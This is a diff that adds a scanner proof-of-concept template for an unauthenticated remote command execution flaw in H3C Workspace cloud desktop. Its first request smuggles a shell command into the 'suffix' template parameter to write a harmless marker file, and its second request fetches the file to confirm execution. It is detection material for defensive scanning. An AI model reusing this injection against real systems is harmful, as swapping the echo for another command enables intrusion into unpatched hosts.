@@ -1,0 +1,92 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-h3c-workspace-advs-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: GET
+      Url: /webui/?g=aaa_portal_auth_adv_submit&tab_name=ad&welcome_word=ad&btn_color=337ab7&suffix=%7Burlenc(%60echo+ts7f3a9c2e8b1d4p6+%3E/usr/local/webui/ts7f3a9c2e8b1d4p6.txt%60)%7D&bkg_flag=0&check_btn_color=&des=undefined
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: suffix 参数的 {urlenc(`...`)} 模板注入执行命令，向 Web 目录写入只含固定标记的探测文件
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.txt
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取探测文件，验证命令确实被执行
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: H3C Workspace
+Tags:
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: H3C Workspace 云桌面 aaa_portal_auth_adv_submit 远程命令执行（取回验证）
+        Description: |
+            H3C Workspace 云桌面（<= E1013P13）广告模板保存接口 /webui/?g=aaa_portal_auth_adv_submit
+            的 suffix 参数支持 {urlenc(`cmd`)} 模板语法并被服务端执行，造成未授权命令执行。
+            判定依据（两步取回验证）：第 1 步注入 `echo ts7f3a9c2e8b1d4p6 > /usr/local/webui/ts7f3a9c2e8b1d4p6.txt`
+            写探测文件，第 2 步 GET /ts7f3a9c2e8b1d4p6.txt；只有命令真的被执行、文件内容包含标记才命中，
+            误报率低。
+            已知边界：覆盖 E1013P13 及之前版本；探测文件为纯文本标记，无危害。
+        Solution: |
+            升级 H3C Workspace 至修复版本；对广告模板参数做白名单校验，禁止模板命令语法。
+        AffectedProducts: ""
+    en:
+        Name: H3C Workspace aaa_portal_auth_adv_submit Remote Command Execution (Fetch-back Verify)
+        Description: |
+            The advertisement template endpoint /webui/?g=aaa_portal_auth_adv_submit of H3C Workspace
+            (<= E1013P13) evaluates the {urlenc(`cmd`)} template syntax in the suffix parameter, leading
+            to unauthenticated command execution.
+            Detection (two-step fetch-back): step 1 injects `echo ts7f3a9c2e8b1d4p6 >
+            /usr/local/webui/ts7f3a9c2e8b1d4p6.txt`, step 2 GETs /ts7f3a9c2e8b1d4p6.txt; a hit requires
+            the executed command to have written the marker file.
+            Known limits: covers E1013P13 and earlier; the probe file is a harmless text marker.
+        Solution: |
+            Upgrade H3C Workspace; whitelist advertisement template parameters and remove template command
+            syntax.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
